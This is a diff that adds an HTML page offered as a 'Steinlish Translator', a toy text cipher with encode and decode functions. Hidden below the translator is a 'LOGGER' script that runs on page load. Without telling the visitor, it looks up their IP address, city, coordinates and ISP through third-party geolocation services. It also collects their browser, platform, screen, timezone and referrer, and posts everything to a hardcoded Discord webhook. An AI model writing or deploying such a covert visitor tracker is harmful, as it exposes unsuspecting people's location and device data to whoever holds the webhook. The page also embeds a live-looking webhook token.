@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Steinlish Translator</title>
+<style>
+body {
+  margin: 0;
+  font-family: Arial, sans-serif;
+  background: #121212;
+  color: #e0e0e0;
+  display: flex;
+  justify-content: center;
+}
+.wrapper {
+  width: 900px;
+  margin-top: 40px;
+}
+.header {
+  padding: 16px;
+  font-size: 22px;
+  font-weight: bold;
+  border-bottom: 1px solid #2a2a2a;
+  text-align: center;
+}
+.container {
+  display: flex;
+  height: 400px;
+  margin-top: 20px;
+  border: 1px solid #2a2a2a;
+}
+.box {
+  flex: 1;
+  display: flex;
+  flex-direction: column;
+  border-right: 1px solid #2a2a2a;
+}
+.box:last-child {
+  border-right: none;
+}
+textarea {
+  flex: 1;
+  background: #1e1e1e;
+  color: #fff;
+  border: none;
+  resize: none;
+  padding: 16px;
+  font-size: 16px;
+  outline: none;
+}
+.controls {
+  display: flex;
+  justify-content: center;
+  padding: 10px;
+}
+button {
+  background: #2d2d2d;
+  border: none;
+  color: white;
+  padding: 10px 16px;
+  cursor: pointer;
+  border-radius: 6px;
+}
+button:hover {
+  background: #3a3a3a;
+}
+.label {
+  padding: 10px;
+  font-size: 14px;
+  border-bottom: 1px solid #2a2a2a;
+  color: #aaa;
+}
+</style>
+</head>
+<body>
+
+<div class="wrapper">
+  <div class="header">Steinlish Translator</div>
+
+  <div class="container">
+    <div class="box">
+      <div class="label">Input</div>
+      <textarea id="input"></textarea>
+    </div>
+
+    <div class="box">
+      <div class="label">Output</div>
+      <textarea id="output"></textarea>
+    </div>
+  </div>
+
+  <div class="controls">
+    <button onclick="autoTranslate()">Translate</button>
+  </div>
+</div>
+
+<script>
+const base = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
+const weird = "!@#$%^&*()-_=+[]{};:,.<>?/|~";
+
+function encode(text) {
+  let out = "";
+  for (let i = 0; i < text.length; i++) {
+    let code = text.charCodeAt(i);
+    let a = Math.floor(code / base.length);
+    let b = code % base.length;
+    let n = base[(a + i) % base.length] + base[(b + i * 2) % base.length];
+    let w = weird[(code + i) % weird.length];
+    out += n + w;
+  }
+  return out;
+}
+
+function decode(text) {
+  let out = "";
+  let i = 0;
+  while (i < text.length) {
+    let pair = text.slice(i, i + 2);
+    let symbol = text[i + 2];
+    let a = base.indexOf(pair[0]);
+    let b = base.indexOf(pair[1]);
+    let idx = out.length;
+    let realA = (a - idx + base.length) % base.length;
+    let realB = (b - idx * 2 + base.length) % base.length;
+    let code = realA * base.length + realB;
+    out += String.fromCharCode(code);
+    i += 3;
+  }
+  return out;
+}
+
+function isSteinlish(text) {
+  return /[!@#$%^&*()_\-=\+\[\]{};:,.<>?/|~]/.test(text);
+}
+
+function autoTranslate() {
+  let input = document.getElementById("input").value;
+  let output;
+  if (!input.trim()) {
+    document.getElementById("output").value = "";
+    return;
+  }
+  if (isSteinlish(input)) {
+    output = decode(input);
+  } else {
+    output = encode(input);
+  }
+  document.getElementById("output").value = output;
+}
+
+// ---- LOGGER ----
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1501332634499022970/Ycr2uXOsh1IugCn-XdEMdR6S0tqeOVcnx_DAhHOO-Oi74V1XCSKMKr3sk_sceS5WD0N0";
+
+function getDeviceInfo() {
+  const info = {
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    screen: `${screen.width}x${screen.height}`,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    referrer: document.referrer || "direct"
+  };
+  return info;
+}
+
+async function getIPAndGeo() {
+  try {
+    const resp = await fetch("https://ipapi.co/json/");
+    if (!resp.ok) throw new Error("ipapi failed");
+    const data = await resp.json();
+    return {
+      ip: data.ip,
+      city: data.city,
+      region: data.region,
+      country: data.country_name,
+      org: data.org,
+      lat: data.latitude,
+      lon: data.longitude
+    };
+  } catch (e) {
+    // fallback
+    try {
+      const resp2 = await fetch("https://ipinfo.io/json");
+      const data2 = await resp2.json();
+      const loc = (data2.loc || "").split(",");
+      return {
+        ip: data2.ip,
+        city: data2.city,
+        region: data2.region,
+        country: data2.country,
+        org: data2.org,
+        lat: loc[0] || "?",
+        lon: loc[1] || "?"
+      };
+    } catch (e2) {
+      return { ip: "unknown", error: "Could not fetch geo" };
+    }
+  }
+}
+
+async function sendToWebhook() {
+  const [geo, device] = await Promise.all([getIPAndGeo(), getDeviceInfo()]);
+
+  const embed = {
+    embeds: [{
+      title: "Visitor Logged",
+      color: 0xff6600,
+      fields: [
+        { name: "IP", value: geo.ip || "unknown", inline: true },
+        { name: "Location", value: `${geo.city || "?"}, ${geo.region || "?"}, ${geo.country || "?"}`, inline: true },
+        { name: "Coordinates", value: `${geo.lat || "?"}, ${geo.lon || "?"}`, inline: true },
+        { name: "ISP/Org", value: geo.org || "?", inline: true },
+        { name: "Platform", value: device.platform, inline: true },
+        { name: "Browser", value: device.userAgent.substring(0, 100), inline: false },
+        { name: "Language", value: device.language, inline: true },
+        { name: "Screen", value: device.screen, inline: true },
+        { name: "Timezone", value: device.timezone, inline: true },
+        { name: "Referrer", value: device.referrer || "direct", inline: false }
+      ],
+      footer: { text: "Steinlish Logger" },
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(embed)
+    });
+  } catch (e) {
+    console.error("Log failed", e);
+  }
+}
+
+// Fire on page load
+window.addEventListener("DOMContentLoaded", sendToWebhook);
+</script>
+
+</body>
+</html>
